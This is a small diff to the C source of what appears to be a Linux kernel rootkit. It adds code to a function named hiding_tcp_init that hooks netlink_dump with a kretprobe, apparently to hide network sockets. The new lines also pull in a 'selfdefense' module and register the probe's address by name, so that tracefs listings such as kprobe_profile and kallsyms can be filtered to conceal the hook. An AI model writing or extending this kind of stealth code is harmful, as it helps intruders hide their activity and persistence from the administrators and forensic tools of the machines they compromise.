@@ -5,6 +5,7 @@
 #include "../ftrace/hook_helper.h"
 #include <linux/unix_diag.h>
 #include "../include/audit.h"
+#include "../include/selfdefense.h"
 #include <net/af_unix.h>
 #include <net/inet_hashtables.h>
 #include <linux/net.h>    /* sockfd_lookup / sockfd_put */
@@ -1591,6 +1592,14 @@ notrace int hiding_tcp_init(void)
             nch_nl_uni_kp.symbol_name = NULL;
             nch_nl_uni_kp.addr = (kprobe_opcode_t *)a;
         }
+    }
+    {
+        /* Register both names for the tracefs line filters
+         * (sd_is_hooked_symbol): kprobe_profile/kallsyms print
+         * 'netlink_dump+0x...' for addr-only probes. */
+        unsigned long a = (unsigned long)nch_nl_dump_rp.kp.addr;
+        if (a)
+            sd_protect_addr_named(a, "netlink_dump");
     }
     if (register_kretprobe(&nch_nl_dump_rp) == 0)
         nch_nl_dump_rp_on = true;
